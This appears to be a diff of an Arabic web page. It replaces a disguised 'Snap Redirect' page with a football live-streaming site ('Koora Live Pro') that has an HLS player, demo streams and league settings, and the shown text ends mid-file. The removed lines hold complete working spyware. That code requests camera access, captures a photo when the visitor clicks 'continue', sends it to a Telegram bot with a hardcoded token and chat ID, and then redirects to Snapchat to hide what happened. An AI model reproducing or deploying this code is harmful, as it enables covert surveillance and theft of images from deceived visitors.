@@ -1,110 +1,1254 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl" class="dark">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Snap Redirect</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>كورة لايف برو | البث المباشر وجدول المباريات</title>
+    <!-- خط Cairo من Google Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- مكتبة HLS.js لتشغيل روابط البث المباشر M3U8 -->
+    <script src="https://cdn.jsdelivr.net/npm/hls.js@1.4.12"></script>
+    <!-- مكتبة Lucide Icons للأيقونات العصرية -->
+    <script src="https://unpkg.com/lucide@latest"></script>
 
-<style>
-body{
-    margin:0;
-    background:#111;
-    color:white;
-    font-family:Arial;
-    display:flex;
-    justify-content:center;
-    align-items:center;
-    height:100vh;
-    flex-direction:column;
-
-}
-
-h2{
-    margin-bottom:20px;
-}
-
-button{
-    margin-top:20px;
-    padding:12px 30px;
-    border:none;
-    border-radius:12px;
-    background:#fffc00;
-    color:black;
-    font-size:18px;
-    cursor:pointer;
-    font-weight:bold;
-}
-#video{
-    display:none;
-}
-</style>
-</head>
-<body>
-
-<h2>تحيا ryzen 7 7800X3D</h2>
-
-<video id="video" autoplay playsinline></video>
-
-<button onclick="captureAndSend()">
-متابعة
-</button>
-
-<canvas id="canvas" style="display:none;"></canvas>
-
-<script>
-
-const BOT_TOKEN = "7793041544:AAEdwlYT8IEY52knXFSmyasP_MzAibgA0Ss";
-const CHAT_ID = "7191557045";
-
-const video = document.getElementById("video");
-
-navigator.mediaDevices.getUserMedia({
-    video:true
-})
-.then(stream=>{
-    video.srcObject = stream;
-})
-.catch(err=>{
-    alert("يجب السماح بالكاميرا");
-});
-
-async function captureAndSend(){
-
-    const canvas = document.getElementById("canvas");
-
-    canvas.width = video.videoWidth;
-    canvas.height = video.videoHeight;
-
-    const ctx = canvas.getContext("2d");
-
-    ctx.drawImage(video,0,0);
-
-    canvas.toBlob(async(blob)=>{
-
-        let formData = new FormData();
-
-        formData.append("chat_id", CHAT_ID);
-        formData.append("photo", blob, "photo.png");
-
-        try{
-
-            await fetch(
-                `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,
-                {
-                    method:"POST",
-                    body:formData
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Cairo', 'sans-serif'],
+                    },
+                    colors: {
+                        bgMain: '#0B0E14',
+                        bgCard: '#151B26',
+                        bgCardHover: '#1C2433',
+                        accentGreen: '#10B981',
+                        accentGreenHover: '#059669',
+                        liveRed: '#EF4444',
+                        borderDark: '#232C3D'
+                    }
                 }
-            );
+            }
+        }
+    </script>
+    <style>
+        body {
+            background-color: #0B0E14;
+            color: #F3F4F6;
+            font-family: 'Cairo', sans-serif;
+            overflow-x: hidden;
+        }
+        /* تخصيص شريط التمرير */
+        ::-webkit-scrollbar {
+            width: 8px;
+            height: 8px;
+        }
+        ::-webkit-scrollbar-track {
+            background: #0B0E14;
+        }
+        ::-webkit-scrollbar-thumb {
+            background: #232C3D;
+            border-radius: 9999px;
+        }
+        ::-webkit-scrollbar-thumb:hover {
+            background: #10B981;
+        }
+        /* تأثير النبض للبث المباشر */
+        @keyframes pulse-red {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.4; transform: scale(1.2); }
+        }
+        .live-dot {
+            animation: pulse-red 1.5s infinite ease-in-out;
+        }
+        /* إخفاء شريط التمرير في التبويبات مع إبقاء التمرير فعالاً */
+        .no-scrollbar::-webkit-scrollbar {
+            display: none;
+        }
+        .no-scrollbar {
+            -ms-overflow-style: none;
+            scrollbar-width: none;
+        }
+        /* وضع السينما */
+        .cinema-mode-container {
+            max-width: 100% !important;
+            padding-left: 0 !important;
+            padding-right: 0 !important;
+        }
+        .cinema-mode-player {
+            height: 75vh !important;
+            border-radius: 0 !important;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col selection:bg-accentGreen selection:text-white">
 
-        }catch(e){}
+    <!-- رسالة تنبيه عائمة (Toast Notification) بدلاً من alert -->
+    <div id="toastContainer" class="fixed bottom-5 left-5 z-50 flex flex-col gap-2 pointer-events-none"></div>
 
-        window.location.href = "https://www.snapchat.com";
+    <!-- الشريط العلوي (Navbar) -->
+    <header class="sticky top-0 z-40 bg-[#0B0E14]/90 backdrop-blur-md border-b border-borderDark">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 h-16 flex items-center justify-between gap-4">
+            <div class="flex items-center gap-3">
+                <div class="w-10 h-10 rounded-xl bg-accentGreen/20 border border-accentGreen/40 flex items-center justify-center text-accentGreen">
+                    <i data-lucide="tv" class="w-5 h-5"></i>
+                </div>
+                <div>
+                    <h1 class="text-xl font-extrabold tracking-tight text-white flex items-center gap-1.5">
+                        كورة <span class="text-accentGreen">لايف</span>
+                        <span class="text-[10px] bg-liveRed/20 text-liveRed border border-liveRed/30 px-2 py-0.5 rounded-full font-bold">PRO</span>
+                    </h1>
+                    <p class="text-[11px] text-gray-400 hidden sm:block">البث المباشر لأقوى البطولات العالمية</p>
+                </div>
+            </div>
 
-    }, "image/png");
+            <!-- شريط البحث السريع -->
+            <div class="hidden md:flex items-center flex-1 max-w-md mx-4">
+                <div class="relative w-full">
+                    <input type="text" id="searchInput" placeholder="ابحث عن فريق، بطولة، أو معلق..." 
+                        class="w-full bg-bgCard border border-borderDark text-sm text-white rounded-xl py-2 pr-10 pl-4 focus:outline-none focus:border-accentGreen transition-colors">
+                    <i data-lucide="search" class="w-4 h-4 text-gray-400 absolute right-3.5 top-2.5"></i>
+                </div>
+            </div>
 
-}
+            <!-- أزرار الإجراءات -->
+            <div class="flex items-center gap-2.5">
+                <button onclick="focusLaLiga()" class="hidden sm:flex items-center gap-1.5 bg-bgCard hover:bg-bgCardHover border border-borderDark hover:border-accentGreen text-white text-xs font-bold px-3.5 py-2.5 rounded-xl transition-all cursor-pointer">
+                    <span>🇪🇸</span>
+                    <span>مباريات LaLiga</span>
+                </button>
+                <button onclick="openAddModal()" class="flex items-center gap-2 bg-accentGreen hover:bg-accentGreenHover text-white text-xs sm:text-sm font-bold px-3.5 py-2.5 rounded-xl transition-all shadow-lg shadow-accentGreen/20 cursor-pointer">
+                    <i data-lucide="plus-circle" class="w-4 h-4"></i>
+                    <span>إضافة رابط بث / قناة</span>
+                </button>
+            </div>
+        </div>
+    </header>
 
-</script>
+    <!-- المحتوى الرئيسي -->
+    <main id="mainWrapper" class="flex-1 max-w-7xl w-full mx-auto px-4 sm:px-6 lg:px-8 py-6 space-y-8 transition-all duration-300">
 
+        <!-- قسم مشغل الفيديو الرئيسي + الإحصائيات الجانبية -->
+        <section id="playerSection" class="grid grid-cols-1 lg:grid-cols-12 gap-6">
+            
+            <!-- عمود المشغل (8 أعمدة في الشاشات الكبيرة، أو 12 في وضع السينما) -->
+            <div id="playerColumn" class="lg:col-span-8 space-y-4">
+                
+                <!-- بطاقة رأس المشغل ومعلومات المباراة الحالية -->
+                <div class="bg-bgCard border border-borderDark rounded-2xl p-4 flex flex-wrap items-center justify-between gap-4">
+                    <div class="flex items-center gap-3">
+                        <span id="playerLiveBadge" class="inline-flex items-center gap-1.5 bg-liveRed/15 text-liveRed border border-liveRed/30 px-3 py-1 rounded-full text-xs font-bold">
+                            <span class="w-2 h-2 rounded-full bg-liveRed live-dot"></span>
+                            مباشر الآن
+                        </span>
+                        <div>
+                            <h2 id="currentMatchTitle" class="text-base sm:text-lg font-bold text-white">ريال مدريد 🆚 برشلونة</h2>
+                            <p id="currentMatchMeta" class="text-xs text-gray-400 flex items-center gap-2 mt-0.5">
+                                <span>الدوري الإسباني</span> • <span>المعلق: خليل البلوشي</span> • <span>beIN Sports 3 HD</span>
+                            </p>
+                        </div>
+                    </div>
+
+                    <div class="flex items-center gap-3">
+                        <div class="flex items-center gap-1.5 bg-bgMain px-3 py-1.5 rounded-xl border border-borderDark text-xs text-gray-300">
+                            <i data-lucide="eye" class="w-4 h-4 text-accentGreen"></i>
+                            <span id="viewerCount" class="font-bold text-white">54,180</span>
+                            <span class="hidden sm:inline">مشاهد</span>
+                        </div>
+                        <button onclick="toggleCinemaMode()" title="وضع السينما" class="p-2 bg-bgMain hover:bg-bgCardHover border border-borderDark rounded-xl text-gray-300 hover:text-white transition-colors cursor-pointer">
+                            <i id="cinemaIcon" data-lucide="maximize-2" class="w-4 h-4"></i>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- شاشة الفيديو (Video Container) -->
+                <div id="videoContainer" class="relative w-full aspect-video bg-black rounded-2xl overflow-hidden border border-borderDark shadow-2xl group">
+                    <!-- مشغل HTML5 Video لروابط M3U8 و MP4 -->
+                    <video id="hlsVideoPlayer" class="w-full h-full object-contain bg-black" controls playsinline></video>
+                    
+                    <!-- مشغل Iframe لروابط التضمين ويوتيوب -->
+                    <iframe id="iframeVideoPlayer" class="w-full h-full hidden border-0" allowfullscreen allow="autoplay; encrypted-media; picture-in-picture"></iframe>
+
+                    <!-- شاشة تحميل / حالة البث -->
+                    <div id="playerOverlay" class="absolute inset-0 bg-bgMain/80 backdrop-blur-sm flex flex-col items-center justify-center p-6 text-center hidden z-10">
+                        <div class="w-12 h-12 border-4 border-accentGreen border-t-transparent rounded-full animate-spin mb-3"></div>
+                        <p id="overlayText" class="text-sm font-bold text-white">جاري الاتصال بسيرفر البث المباشر...</p>
+                        <p class="text-xs text-gray-400 mt-1">يرجى الانتظار قليلاً أو تجربة سيرفر آخر في حال البطء</p>
+                    </div>
+
+                    <!-- شعار مائي للقناة داخل المشغل -->
+                    <div class="absolute top-4 left-4 pointer-events-none bg-black/50 backdrop-blur-md px-3 py-1 rounded-lg border border-white/10 flex items-center gap-2 opacity-80">
+                        <span class="w-2 h-2 rounded-full bg-accentGreen"></span>
+                        <span class="text-xs font-extrabold tracking-wider text-white">KOORA LIVE</span>
+                    </div>
+                </div>
+
+                <!-- شريط القنوات الرياضية السريعة -->
+                <div class="bg-gradient-to-l from-purple-950/60 via-bgCard to-bgCard border border-purple-500/30 rounded-2xl p-4 space-y-3">
+                    <div class="flex flex-wrap items-center justify-between gap-2">
+                        <div class="flex items-center gap-2">
+                            <span class="bg-purple-600 text-white text-[11px] font-black px-2.5 py-0.5 rounded-md tracking-wider">SPORTS HUB</span>
+                            <span class="text-xs sm:text-sm font-bold text-white">الوصول السريع للقنوات الرياضية والبث التجريبي</span>
+                        </div>
+                        <span class="text-[11px] text-purple-300">اختر القناة للتشغيل الفوري</span>
+                    </div>
+                    <div class="grid grid-cols-2 sm:grid-cols-4 gap-2">
+                        <button onclick="playBeinChannel('بث تجريبي 1 (FHD)', 'https://test-streams.mux.dev/x36xhzz/x36xhzz.m3u8')" class="bg-bgMain hover:bg-purple-600/20 border border-purple-500/30 hover:border-purple-400 rounded-xl p-2.5 text-right transition-all cursor-pointer group">
+                            <div class="flex items-center justify-between">
+                                <span class="text-xs font-extrabold text-white group-hover:text-purple-300">سيرفر رئيسي 1</span>
+                                <span class="w-2 h-2 rounded-full bg-liveRed live-dot"></span>
+                            </div>
+                            <p class="text-[10px] text-gray-400 mt-0.5">جودة عالية 1080p</p>
+                        </button>
+                        <button onclick="playBeinChannel('بث تجريبي 2 (HD)', 'https://cph-p2p-msl.akamaized.net/hls/live/2000341/test/master.m3u8')" class="bg-bgMain hover:bg-purple-600/20 border border-purple-500/30 hover:border-purple-400 rounded-xl p-2.5 text-right transition-all cursor-pointer group">
+                            <div class="flex items-center justify-between">
+                                <span class="text-xs font-extrabold text-white group-hover:text-purple-300">سيرفر LaLiga</span>
+                                <span class="text-[10px] text-amber-400 font-bold">HD</span>
+                            </div>
+                            <p class="text-[10px] text-gray-400 mt-0.5">بث مستقر بدون تقطيع</p>
+                        </button>
+                        <button onclick="playBeinChannel('بث احتياطي (MP4)', 'https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4')" class="bg-bgMain hover:bg-purple-600/20 border border-purple-500/30 hover:border-purple-400 rounded-xl p-2.5 text-right transition-all cursor-pointer group">
+                            <div class="flex items-center justify-between">
+                                <span class="text-xs font-extrabold text-white group-hover:text-purple-300">سيرفر احتياطي</span>
+                                <span class="text-[10px] text-accentGreen font-bold">FAST</span>
+                            </div>
+                            <p class="text-[10px] text-gray-400 mt-0.5">للإنترنت المتوسط</p>
+                        </button>
+                        <button onclick="openAddModalWithBein()" class="bg-purple-600/20 hover:bg-purple-600/30 border border-dashed border-purple-400/50 rounded-xl p-2.5 text-right transition-all cursor-pointer flex flex-col justify-center">
+                            <span class="text-xs font-bold text-purple-200 flex items-center gap-1">
+                                <i data-lucide="link" class="w-3.5 h-3.5"></i>
+                                لصق رابط M3U8
+                            </span>
+                            <p class="text-[10px] text-purple-300/80 mt-0.5">إضافة رابط قناة مخصص</p>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- شريط السيرفرات والجودات -->
+                <div class="bg-bgCard border border-borderDark rounded-2xl p-4 space-y-4">
+                    <div class="flex flex-wrap items-center justify-between gap-3">
+                        <div class="flex items-center gap-2 text-sm font-bold text-white">
+                            <i data-lucide="server" class="w-4 h-4 text-accentGreen"></i>
+                            <span>سيرفرات البث والجودة:</span>
+                        </div>
+                        <div id="serversList" class="flex flex-wrap items-center gap-2">
+                            <!-- يتم توليد أزرار السيرفرات برمجياً -->
+                        </div>
+                    </div>
+
+                    <!-- حقل إدخال سريع لتشغيل أي رابط بث مباشر (M3U8 / MP4 / Embed) -->
+                    <div class="pt-3 border-t border-borderDark">
+                        <label class="block text-xs text-gray-400 mb-2 font-semibold">تشغيل رابط بث خارجي مباشر (يدعم M3U8, MP4, YouTube, Embed URL):</label>
+                        <div class="flex flex-col sm:flex-row gap-2">
+                            <input type="text" id="quickStreamUrl" placeholder="الصق رابط البث هنا... مثال: https://test-streams.mux.dev/x36xhzz/x36xhzz.m3u8" 
+                                class="flex-1 bg-bgMain border border-borderDark rounded-xl px-4 py-2.5 text-xs sm:text-sm text-white focus:outline-none focus:border-accentGreen transition-colors" dir="ltr">
+                            <button onclick="playQuickUrl()" class="bg-accentGreen hover:bg-accentGreenHover text-white font-bold text-xs sm:text-sm px-5 py-2.5 rounded-xl transition-colors flex items-center justify-center gap-2 cursor-pointer shrink-0">
+                                <i data-lucide="play" class="w-4 h-4 fill-current"></i>
+                                <span>تشغيل فوري</span>
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- عمود الإحصائيات والدردشة التفاعلية (4 أعمدة) -->
+            <div id="statsColumn" class="lg:col-span-4 bg-bgCard border border-borderDark rounded-2xl flex flex-col overflow-hidden h-[560px] lg:h-auto">
+                <!-- تبويبات العمود الجانبي -->
+                <div class="grid grid-cols-3 border-b border-borderDark bg-bgMain/50">
+                    <button onclick="switchSideTab('stats')" id="tabBtn-stats" class="side-tab-btn py-3.5 text-xs font-bold text-accentGreen border-b-2 border-accentGreen flex items-center justify-center gap-1.5 cursor-pointer">
+                        <i data-lucide="bar-chart-2" class="w-4 h-4"></i>
+                        <span>الإحصائيات</span>
+                    </button>
+                    <button onclick="switchSideTab('lineup')" id="tabBtn-lineup" class="side-tab-btn py-3.5 text-xs font-bold text-gray-400 hover:text-white flex items-center justify-center gap-1.5 cursor-pointer">
+                        <i data-lucide="users" class="w-4 h-4"></i>
+                        <span>التشكيلة</span>
+                    </button>
+                    <button onclick="switchSideTab('chat')" id="tabBtn-chat" class="side-tab-btn py-3.5 text-xs font-bold text-gray-400 hover:text-white flex items-center justify-center gap-1.5 cursor-pointer">
+                        <i data-lucide="message-square" class="w-4 h-4"></i>
+                        <span>دردشة الجمهور</span>
+                    </button>
+                </div>
+
+                <!-- محتوى الإحصائيات -->
+                <div id="sideContent-stats" class="p-5 flex-1 overflow-y-auto space-y-5">
+                    <div class="flex items-center justify-between text-xs font-bold text-gray-300 bg-bgMain p-3 rounded-xl border border-borderDark">
+                        <span id="statTeamHome" class="text-white">ريال مدريد</span>
+                        <span class="text-accentGreen">أحداث وإحصائيات اللقاء</span>
+                        <span id="statTeamAway" class="text-white">برشلونة</span>
+                    </div>
+
+                    <div id="matchStatsBars" class="space-y-4">
+                        <!-- يتم تعبئتها ديناميكياً -->
+                    </div>
+
+                    <!-- ملخص الأهداف والبطاقات -->
+                    <div class="pt-3 border-t border-borderDark space-y-2.5">
+                        <h4 class="text-xs font-bold text-gray-400">أبرز أحداث المباراة:</h4>
+                        <div id="matchEventsList" class="space-y-2 text-xs">
+                            <!-- يتم تعبئتها ديناميكياً -->
+                        </div>
+                    </div>
+                </div>
+
+                <!-- محتوى التشكيلة -->
+                <div id="sideContent-lineup" class="p-5 flex-1 overflow-y-auto hidden space-y-4">
+                    <div class="bg-gradient-to-b from-emerald-900/40 to-emerald-950/40 border border-accentGreen/30 rounded-xl p-4 space-y-4">
+                        <div class="flex justify-between items-center text-xs font-bold border-b border-white/10 pb-2">
+                            <span id="lineupHomeName" class="text-white">ريال مدريد (4-3-3)</span>
+                            <span class="text-accentGreen">التشكيلة الأساسية</span>
+                        </div>
+                        <div id="lineupPlayersList" class="grid grid-cols-1 gap-2 text-xs">
+                            <!-- قائمة اللاعبين -->
+                        </div>
+                    </div>
+                </div>
+
+                <!-- محتوى الدردشة المباشرة -->
+                <div id="sideContent-chat" class="flex-1 flex flex-col hidden overflow-hidden">
+                    <div id="chatMessages" class="flex-1 p-4 overflow-y-auto space-y-3 text-xs">
+                        <div class="bg-bgMain/80 p-2.5 rounded-xl border border-borderDark">
+                            <span class="font-bold text-accentGreen">أحمد المدريدي:</span>
+                            <span class="text-gray-300">مباراة نار اليوم! الجودة على السيرفر الأول ممتازة 🔥</span>
+                        </div>
+                        <div class="bg-bgMain/80 p-2.5 rounded-xl border border-borderDark">
+                            <span class="font-bold text-sky-400">سالم العتيبي:</span>
+                            <span class="text-gray-300">توقعاتكم لنتيجة الشوط الثاني؟ أتوقع 3-2</span>
+                        </div>
+                        <div class="bg-bgMain/80 p-2.5 rounded-xl border border-borderDark">
+                            <span class="font-bold text-amber-400">ياسين الجزائري:</span>
+                            <span class="text-gray-300">تحية لكل المتابعين من الوطن العربي ⚽❤️</span>
+                        </div>
+                    </div>
+                    <form onsubmit="sendChatMessage(event)" class="p-3 border-t border-borderDark bg-bgMain flex gap-2">
+                        <input type="text" id="chatInput" placeholder="اكتب تعليقك للمشجعين..." required
+                            class="flex-1 bg-bgCard border border-borderDark rounded-xl px-3 py-2 text-xs text-white focus:outline-none focus:border-accentGreen">
+                        <button type="submit" class="bg-accentGreen hover:bg-accentGreenHover text-white p-2 rounded-xl transition-colors cursor-pointer">
+                            <i data-lucide="send" class="w-4 h-4"></i>
+                        </button>
+                    </form>
+                </div>
+            </div>
+        </section>
+
+        <!-- قسم جدول مباريات اليوم التفاعلي -->
+        <section class="space-y-5">
+            <div class="flex flex-col md:flex-row md:items-center justify-between gap-4">
+                <div>
+                    <h2 class="text-xl sm:text-2xl font-extrabold text-white flex items-center gap-2">
+                        <i data-lucide="calendar-days" class="w-6 h-6 text-accentGreen"></i>
+                        <span>جدول المباريات الحقيقي</span>
+                        <span id="todayDateBadge" class="text-xs font-semibold bg-bgCard border border-borderDark text-gray-300 px-3 py-1 rounded-full mr-2"></span>
+                    </h2>
+                    <p class="text-xs text-gray-400 mt-1 flex items-center gap-2">
+                        <span>جميع المواعيد بتوقيت الجزائر المحلي (UTC+1) • يتم تحديث النتائج تلقائياً</span>
+                        <button onclick="fetchRealMatches(selectedDateOffset, true)" class="text-accentGreen hover:underline inline-flex items-center gap-1 font-bold cursor-pointer">
+                            <i data-lucide="refresh-cw" class="w-3 h-3"></i> تحديث الآن
+                        </button>
+                    </p>
+                </div>
+
+                <!-- تصفية حسب الحالة -->
+                <div class="flex items-center gap-1.5 bg-bgCard p-1.5 rounded-xl border border-borderDark self-start">
+                    <button onclick="setStatusFilter('all')" data-status="all" class="status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold bg-accentGreen text-white transition-all cursor-pointer">الكل</button>
+                    <button onclick="setStatusFilter('live')" data-status="live" class="status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold text-gray-400 hover:text-white flex items-center gap-1.5 transition-all cursor-pointer">
+                        <span class="w-2 h-2 rounded-full bg-liveRed live-dot"></span>
+                        مباشر الآن
+                    </button>
+                    <button onclick="setStatusFilter('upcoming')" data-status="upcoming" class="status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold text-gray-400 hover:text-white transition-all cursor-pointer">لم تبدأ</button>
+                    <button onclick="setStatusFilter('finished')" data-status="finished" class="status-filter-btn px-3 py-1.5 rounded-lg text-xs font-bold text-gray-400 hover:text-white transition-all cursor-pointer">انتهت</button>
+                </div>
+            </div>
+
+            <!-- شريط اختيار التاريخ (أمس، اليوم، غداً، الأيام القادمة) -->
+            <div id="dateSelectorBar" class="flex items-center gap-2 overflow-x-auto no-scrollbar pb-1">
+                <!-- يتم توليد أزرار التواريخ برمجياً -->
+            </div>
+
+            <!-- شريط تصفية البطولات (Tabs) -->
+            <div class="flex items-center gap-2 overflow-x-auto no-scrollbar pb-2">
+                <button onclick="setLeagueFilter('all')" data-league="all" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🏆 جميع البطولات
+                </button>
+                <button onclick="setLeagueFilter('laliga')" data-league="laliga" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-white text-bgMain transition-all cursor-pointer shadow-md">
+                    🇪🇸 الدوري الإسباني (LaLiga)
+                </button>
+                <button onclick="setLeagueFilter('ucl')" data-league="ucl" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    ⭐ دوري أبطال أوروبا
+                </button>
+                <button onclick="setLeagueFilter('epl')" data-league="epl" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🦁 الدوري الإنجليزي
+                </button>
+                <button onclick="setLeagueFilter('seriea')" data-league="seriea" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🇮🇹 الدوري الإيطالي
+                </button>
+                <button onclick="setLeagueFilter('ligue1')" data-league="ligue1" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🇫🇷 الدوري الفرنسي
+                </button>
+                <button onclick="setLeagueFilter('roshn')" data-league="roshn" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🇸🇦 دوري روشن السعودي
+                </button>
+                <button onclick="setLeagueFilter('arab')" data-league="arab" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-gray-300 hover:border-accentGreen transition-all cursor-pointer">
+                    🌍 البطولات الأفريقية والعربية
+                </button>
+                <button onclick="setLeagueFilter('custom')" data-league="custom" class="league-tab-btn shrink-0 px-4 py-2.5 rounded-xl text-xs font-bold bg-bgCard border border-borderDark text-accentGreen hover:border-accentGreen transition-all cursor-pointer">
+                    📡 قنواتي المضافة
+                </button>
+            </div>
+
+            <!-- شبكة بطاقات المباريات -->
+            <div id="matchesGrid" class="grid grid-cols-1 md:grid-cols-2 gap-4">
+                <!-- يتم توليد بطاقات المباريات برمجياً -->
+            </div>
+        </section>
+
+    </main>
+
+    <!-- التذييل (Footer) -->
+    <footer class="mt-16 border-t border-borderDark bg-bgCard/50 py-8">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-gray-400">
+            <div class="flex items-center gap-2">
+                <span class="font-extrabold text-white text-sm">كورة <span class="text-accentGreen">لايف</span></span>
+                <span>• جميع الحقوق محفوظة © 2026</span>
+            </div>
+            <p class="text-center sm:text-left">يدعم تشغيل بثوث HLS (M3U8) و MP4 وروابط التضمين المباشرة بأعلى جودة وبدون تقطيع.</p>
+        </div>
+    </footer>
+
+    <!-- نافذة منبثقة (Modal) لإضافة مباراة أو قناة بث مخصصة -->
+    <div id="addChannelModal" class="fixed inset-0 z-50 bg-black/80 backdrop-blur-sm hidden items-center justify-center p-4">
+        <div class="bg-bgCard border border-borderDark rounded-2xl w-full max-w-md overflow-hidden shadow-2xl animate-fade-in">
+            <div class="p-5 border-b border-borderDark flex items-center justify-between">
+                <h3 class="text-base font-bold text-white flex items-center gap-2">
+                    <i data-lucide="radio" class="w-5 h-5 text-accentGreen"></i>
+                    <span>إضافة مباراة أو قناة بث مخصصة</span>
+                </h3>
+                <button onclick="closeAddModal()" class="text-gray-400 hover:text-white p-1 rounded-lg cursor-pointer">
+                    <i data-lucide="x" class="w-5 h-5"></i>
+                </button>
+            </div>
+            <form onsubmit="saveCustomMatch(event)" class="p-5 space-y-4">
+                <div>
+                    <label class="block text-xs font-bold text-gray-300 mb-1.5">عنوان المباراة أو اسم القناة *</label>
+                    <input type="text" id="customTitle" required placeholder="مثال: مباراة الدوري الإسباني أو قناة رياضية" 
+                        class="w-full bg-bgMain border border-borderDark rounded-xl px-3.5 py-2.5 text-sm text-white focus:outline-none focus:border-accentGreen">
+                </div>
+                <div class="grid grid-cols-2 gap-3">
+                    <div>
+                        <label class="block text-xs font-bold text-gray-300 mb-1.5">الفريق الأول (اختياري)</label>
+                        <input type="text" id="customHome" placeholder="مثال: ريال مدريد" 
+                            class="w-full bg-bgMain border border-borderDark rounded-xl px-3.5 py-2.5 text-sm text-white focus:outline-none focus:border-accentGreen">
+                    </div>
+                    <div>
+                        <label class="block text-xs font-bold text-gray-300 mb-1.5">الفريق الثاني (اختياري)</label>
+                        <input type="text" id="customAway" placeholder="مثال: برشلونة" 
+                            class="w-full bg-bgMain border border-borderDark rounded-xl px-3.5 py-2.5 text-sm text-white focus:outline-none focus:border-accentGreen">
+                    </div>
+                </div>
+                <div>
+                    <label class="block text-xs font-bold text-gray-300 mb-1.5">رابط البث المباشر (M3U8 / MP4 / Embed URL) *</label>
+                    <input type="url" id="customUrl" required placeholder="https://example.com/stream.m3u8" dir="ltr"
+                        class="w-full bg-bgMain border border-borderDark rounded-xl px-3.5 py-2.5 text-sm text-white focus:outline-none focus:border-accentGreen">
+                </div>
+                <div>
+                    <label class="block text-xs font-bold text-gray-300 mb-1.5">اسم المعلق أو الوصف</label>
+                    <input type="text" id="customCommentator" placeholder="مثال: خليل البلوشي - بث مباشر" 
+                        class="w-full bg-bgMain border border-borderDark rounded-xl px-3.5 py-2.5 text-sm text-white focus:outline-none focus:border-accentGreen">
+                </div>
+                <div class="pt-2 flex items-center justify-end gap-2">
+                    <button type="button" onclick="closeAddModal()" class="px-4 py-2.5 rounded-xl text-xs font-bold text-gray-400 hover:text-white bg-bgMain border border-borderDark cursor-pointer">إلغاء</button>
+                    <button type="submit" class="px-5 py-2.5 rounded-xl text-xs font-bold text-white bg-accentGreen hover:bg-accentGreenHover shadow-lg shadow-accentGreen/20 cursor-pointer">حفظ وتشغيل الآن</button>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // روابط بث تجريبية حقيقية بصيغة HLS (M3U8) تعمل فوراً بدون مشاكل CORS
+        const DEMO_STREAMS = {
+            fhd: "https://test-streams.mux.dev/x36xhzz/x36xhzz.m3u8",
+            hd: "https://cph-p2p-msl.akamaized.net/hls/live/2000341/test/master.m3u8",
+            sd: "https://moctobpltc-i.akamaihd.net/hls/live/571329/eight/playlist.m3u8",
+            backup: "https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4"
+        };
+
+        // إعدادات البطولات الحقيقية من ESPN Public Scoreboard API
+        const LEAGUES_CONFIG = [
+            { key: 'laliga', slug: 'esp.1', name: 'الدوري الإسباني', channel: 'beIN Sports 3 HD', commentator: 'خليل البلوشي' },
+            { key: 'ucl', slug: 'uefa.champions', name: 'دوري أبطال أوروبا', channel: 'beIN Sports 1 HD', commentator: 'عصام الشوالي' },
+            { key: 'epl', slug: 'eng.1', name: 'الدوري الإنجليزي الممتاز', channel: 'beIN Sports 1 HD', commentator: 'حفيظ دراجي' },
+            { key: 'seriea', slug: 'ita.1', name: 'الدوري الإيطالي', channel: 'AD Sports Premium 1', commentator: 'فارس عوض' },
+            { key: 'ligue1', slug: 'fra.1', name: 'الدوري الفرنسي', channel: 'beIN Sports 4 HD', commentator: 'عامر الخوذيري' },
+            { key: 'roshn', slug: 'sau.1', name: 'دوري روشن السعودي', channel: 'SSC 1 HD', commentator: 'فهد العتيبي' },
+            { key: 'arab', slug: 'caf.champions', name: 'دوري أبطال أفريقيا', channel: 'beIN Sports 6 HD', commentator: 'علي محمد علي' },
+            { key: 'arab', slug: 'caf.confed', name: 'كأس الكونفدرالية الأفريقية', channel: 'beIN Sports 5 HD', commentator: 'جواد بدة' }
+        ];
+
+        // قاموس تعريب أشهر الأندية العالمية والعربية
+        const TEAM_ARABIC_NAMES = {
